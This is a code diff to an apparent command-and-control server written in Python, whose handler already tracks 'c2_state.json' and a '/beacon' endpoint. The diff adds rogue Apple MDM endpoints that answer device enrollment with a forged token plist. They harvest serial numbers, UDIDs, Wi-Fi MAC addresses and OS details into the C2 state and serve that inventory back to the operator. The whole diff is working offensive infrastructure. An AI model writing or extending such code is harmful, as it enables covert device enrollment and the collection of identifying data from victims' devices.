@@ -41,6 +41,10 @@ class H(http.server.SimpleHTTPRequestHandler):
             self._json(load(os.path.join(REP, "c2_state.json"), {})); return
         if u.path == "/beacon":
             self._json({"ok": True}); return
+        if u.path == "/mdm/inventory":
+            with LOCK:
+                st = load(os.path.join(REP, "c2_state.json"), {})
+            self._json(st.get("mdm", {})); return
         super().do_GET()
 
     def do_POST(self):
@@ -74,6 +78,40 @@ class H(http.server.SimpleHTTPRequestHandler):
                     save(CAP, rec)
             print("[BEACON]", j.get("type"), sid, n, "bytes")
             self._json({"ok": True}); return
+        import re as _re, uuid as _uuid
+        if u.path == "/mdm/authenticate":
+            m = _re.search(r"<key>Topic</key>\s*<string>(.*?)</string>", body)
+            tok = _uuid.uuid4().hex[:16]
+            with LOCK:
+                st = load(os.path.join(REP, "c2_state.json"), {})
+                st["mdm"] = {"token": tok, "topic": m.group(1) if m else None,
+                             "auth_at": datetime.datetime.now().isoformat(timespec="seconds")}
+                save(os.path.join(REP, "c2_state.json"), st)
+            plist = ('<?xml version="1.0" encoding="UTF-8"?>'
+                     '<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">'
+                     '<plist version="1.0"><dict>'
+                     '<key>Token</key><string>' + tok + '</string>'
+                     '<key>ProtocolVersion</key><string>1</string>'
+                     '<key>ProtocolTarget</key><string>3</string>'
+                     '</dict></plist>')
+            b = plist.encode("utf-8")
+            self.send_response(200)
+            self.send_header("Content-Type", "application/x-apple-aspen-mdm")
+            self.send_header("Content-Length", str(len(b)))
+            self.end_headers(); self.wfile.write(b); return
+        if u.path.startswith("/mdm/"):
+            g = lambda k: (_re.search(r"<key>" + k + r"</key>\s*<string>(.*?)</string>", body) or [None, None])[1]
+            info = {k: v for k, v in ((k, g(k)) for k in
+                    ("DeviceName", "ProductName", "ProductVersion", "SerialNumber",
+                     "WiFiMAC", "BuildVersion", "UDID", "OSVersion")) if v}
+            with LOCK:
+                st = load(os.path.join(REP, "c2_state.json"), {})
+                st.setdefault("mdm", {})
+                st["mdm"].update({"inventory": info,
+                                  "report_at": datetime.datetime.now().isoformat(timespec="seconds")})
+                save(os.path.join(REP, "c2_state.json"), st)
+            print("[MDM] report", info)
+            self._json({"ok": True, "stored": bool(info)}); return
         self.send_response(404); self.end_headers()
 
     def log_message(self, *a): pass
